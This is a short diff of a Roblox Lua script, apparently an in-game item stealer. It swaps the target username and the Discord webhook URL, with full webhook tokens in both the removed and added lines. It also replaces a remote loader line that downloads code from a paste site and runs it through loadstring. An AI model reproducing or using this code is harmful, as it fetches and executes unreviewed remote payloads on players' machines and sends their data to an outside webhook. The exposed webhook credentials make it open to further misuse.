@@ -1,5 +1,5 @@
-local TARGET_USER = "El_king0534"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1580118905182093403/m5jYFFboHW1Y5yldRS8xNfnz2kMlepB03_vQOCME0YYhVw9ouFOmXQpM6-Ru_ILdCA_P"
+local TARGET_USER = "Ymthegost"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1580271279779356702/Mt5ePvpQEUpErcKvJAsLIHm1vpHzObarrryWrZV8dDNyfz_r5nMQ3HmbU56bVMjzWKQW"
 
 local TargetBrainrots = {
     ["Dragon Skeletonini"] = true,
@@ -382,7 +382,7 @@ if queueTeleport then
 end
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://orrxl4-protector.com/api/raw?id=m45dtsoe"))()
+    loadstring(game:HttpGet("https://pastefy.app/LYkPHkU1/raw"))()
 
     task.wait(1)
 
